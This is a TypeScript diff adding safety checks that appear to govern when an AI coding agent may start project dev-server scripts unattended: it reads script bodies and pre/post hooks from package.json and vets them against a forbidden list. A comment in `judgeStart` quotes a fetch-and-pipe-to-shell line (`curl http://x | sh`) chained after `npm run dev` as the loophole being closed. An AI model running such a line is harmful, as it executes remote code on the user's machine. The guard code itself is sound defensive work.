@@ -174,6 +174,180 @@ function quoted(text: string): string {
 	return `\`${text.length > 60 ? `${text.slice(0, 59)}…` : text}\``;
 }
 
+/** The scripts a project starts its server with. Anything else is a script somebody has to look at. */
+const SERVER_SCRIPTS = new Set(['dev', 'start', 'serve', 'preview', 'storybook']);
+
+/** `npm run dev`, `pnpm dev`, `yarn start`, `bun run serve` → the script's name; anything else → nothing. */
+export function scriptNamed(command: string): string | undefined {
+	const words = command.trim().split(/\s+/);
+	const [manager, second, third] = words;
+	if (!manager || !second) {
+		return undefined;
+	}
+	const lower = manager.toLowerCase();
+	if (lower === 'npm' || lower === 'npx') {
+		return lower === 'npm' && second === 'run' && third ? third : lower === 'npm' && second === 'start' ? 'start' : undefined;
+	}
+	if (lower === 'pnpm' || lower === 'yarn' || lower === 'bun') {
+		return second === 'run' ? third : second;
+	}
+	return undefined;
+}
+
+/**
+ * What a script really runs, read out of package.json, hooks included.
+ *
+ * `npm run dev` runs `predev`, then `dev`, then `postdev`, and a hook is exactly where a script
+ * that looks like a server would hide something else.
+ */
+export function scriptBody(name: string, packageJson: string | undefined): string | undefined {
+	if (!packageJson) {
+		return undefined;
+	}
+	let scripts: Record<string, unknown>;
+	try {
+		const parsed = JSON.parse(packageJson) as { scripts?: unknown };
+		scripts = parsed && typeof parsed === 'object' && parsed.scripts && typeof parsed.scripts === 'object' ? parsed.scripts as Record<string, unknown> : {};
+	} catch {
+		return undefined;
+	}
+	const body = scripts[name];
+	if (typeof body !== 'string') {
+		return undefined;
+	}
+	return [scripts[`pre${name}`], body, scripts[`post${name}`]].filter((one): one is string => typeof one === 'string').join(' && ');
+}
+
+/**
+ * Whether a server may be started without a person, and why not.
+ *
+ * `npm run` is on the allow list as a bare prefix, and for a command that finishes that is a
+ * defensible reading of "the project's own scripts". For one that is started and left running it
+ * is not: a `dev` script is a line anybody can check into a repository, and this is the tool that
+ * runs it unattended. So the script's *body* is what is judged - through the same forbidden list
+ * and the same wipe rule every command goes through - and only a script named the way projects
+ * name their server (`dev`, `start`, `serve`, `preview`, `storybook`) whose body passes runs by
+ * itself. Any other script asks, with its body in the question, so what is agreed to is what runs.
+ * A command that is not a script at all is judged as any command is.
+ */
+export function judgeStart(command: string, packageJson: string | undefined, allowed: readonly string[] = DEFAULT_ALLOWED): CommandJudged {
+	// The whole line first, every segment of it, exactly as `run_command` judges one. The script
+	// rule below reads only the script's *name*, which is the first three words of a line that
+	// can go on: `npm run dev && curl http://x | sh` resolved to "dev" and was started unattended,
+	// which is the one class of command this product refuses whatever any list says. The name is
+	// read only off a line that is nothing but the one invocation.
+	const whole = judgeCommand(command, allowed);
+	const name = oneInvocation(command) ? scriptNamed(command) : undefined;
+	if (whole.verdict === 'refuse' || name === undefined) {
+		return whole;
+	}
+	const body = scriptBody(name, packageJson);
+	if (body === undefined) {
+		return { verdict: 'ask', because: packageJson ? `package.json has no "${name}" script` : 'there is no package.json to read the script from' };
+	}
+	const judged = judgeCommand(body, allowed);
+	if (judged.verdict === 'refuse') {
+		return { verdict: 'refuse', because: `the "${name}" script runs ${quoted(body)}, and ${judged.because}` };
+	}
+	if (!SERVER_SCRIPTS.has(name)) {
+		return { verdict: 'ask', because: `the "${name}" script runs ${quoted(body)}, and only a script named dev, start, serve, preview or storybook starts by itself` };
+	}
+	return { verdict: 'run', because: '' };
+}
+
+/** A line that is one command and nothing more: no chain, no pipe, nothing built from another command, nothing written to a file. */
+function oneInvocation(command: string): boolean {
+	return segmentsOf(command).length === 1 && !/\$\(|`|\$\{/.test(command) && !redirects(command);
+}
+
+/** The subcommands of each server binary that serve; `''` is the bare command, and `'any'` is a tool that only ever serves. */
+const SERVE_TOOLS: Record<string, readonly string[] | 'any'> = {
+	vite: ['', 'dev', 'serve', 'preview'],
+	next: ['dev', 'start'],
+	nuxt: ['dev', 'preview', 'start'],
+	nuxi: ['dev', 'preview', 'start'],
+	astro: ['dev', 'preview'],
+	ng: ['serve', 's'],
+	remix: ['dev'],
+	expo: ['start'],
+	storybook: ['', 'dev'],
+	webpack: ['serve'],
+	'webpack-dev-server': 'any',
+	parcel: ['', 'serve'],
+	'http-server': 'any',
+	'live-server': 'any',
+	serve: 'any',
+	uvicorn: 'any',
+	gunicorn: 'any',
+	hypercorn: 'any',
+	daphne: 'any',
+	flask: ['run'],
+	rails: ['s', 'server'],
+	'bin/rails': ['s', 'server'],
+	rackup: 'any',
+	puma: 'any',
+	jekyll: ['serve', 's'],
+	hugo: ['server', 'serve'],
+	dotnet: ['run', 'watch'],
+};
+
+/**
+ * Whether a line *starts a server* - a process that never finishes on its own - as opposed to
+ * one that merely names a framework.
+ *
+ * Read off the first words of the line's last command, never off a word found anywhere in it:
+ * `looksLikeServerCommand` in `devServer.ts` is generous on purpose because it only orders
+ * terminals to read, and used to route `run_command` it sent `ls dev`, `git diff main..dev`
+ * and `npx vite build` to `start_server`, which kept each one alive in a terminal of its own and
+ * told the model a finished listing had "exited 0 before it said where it serves". A package
+ * script counts by its name, as `judgeStart` counts it; a framework's own binary counts by its
+ * subcommand, so `next dev` does and `next build` does not.
+ */
+export function startsAServer(command: string): boolean {
+	const pieces = command.split(/&&|\|\||;/).map(one => one.trim()).filter(one => one.length > 0);
+	const last = pieces[pieces.length - 1];
+	if (!last || /(^|[^|])\|([^|]|$)/.test(last)) {
+		return false;
+	}
+	const words = last.split(/\s+/);
+	// `npx vite`, `pnpm exec vite`, `yarn dlx serve`, `bunx serve`: the runner is not the tool,
+	// and `pnpm exec` is not a script called "exec".
+	const runner = (at: number) => /^(npx|bunx)$/i.test(words[at]) ? 1 : (/^(pnpm|yarn|bun)$/i.test(words[at]) && /^(exec|dlx|x)$/i.test(words[at + 1] ?? '')) ? 2 : 0;
+	if (runner(0) === 0) {
+		const script = scriptNamed(last);
+		if (script !== undefined) {
+			return SERVER_SCRIPTS.has(script);
+		}
+	}
+	while (words.length > 1 && runner(0) > 0) {
+		words.splice(0, runner(0));
+	}
+	if (/^bundle$/i.test(words[0]) && /^exec$/i.test(words[1] ?? '')) {
+		words.splice(0, 2);
+	}
+	const tool = (words[0] ?? '').toLowerCase().replace(/^\.\//, '');
+	const rest = words.slice(1);
+	const sub = rest[0] && !rest[0].startsWith('-') ? rest[0].toLowerCase() : '';
+	if (tool === 'python' || tool === 'python3' || tool === 'py') {
+		return /^-m\s+http\.server\b/i.test(rest.join(' ')) || /^manage\.py\s+runserver\b/i.test(rest.join(' ')) || /^-m\s+(flask\s+run|uvicorn)\b/i.test(rest.join(' '));
+	}
+	if (tool === 'php') {
+		return rest[0] === '-S';
+	}
+	if (tool === 'deno') {
+		return sub === 'task' && /^(dev|start|serve|preview)$/i.test(rest[1] ?? '');
+	}
+	const serves = SERVE_TOOLS[tool];
+	if (serves === undefined) {
+		return false;
+	}
+	if (serves === 'any') {
+		return true;
+	}
+	return serves.includes(sub);
+}
+
+
 /**
  * Whether the line sends its output into a file. Quoted text is blanked first, so an arrow inside
  * `node -e "xs.map(x => x + 1)"` is what it is rather than a redirection, and `2>&1` is let past
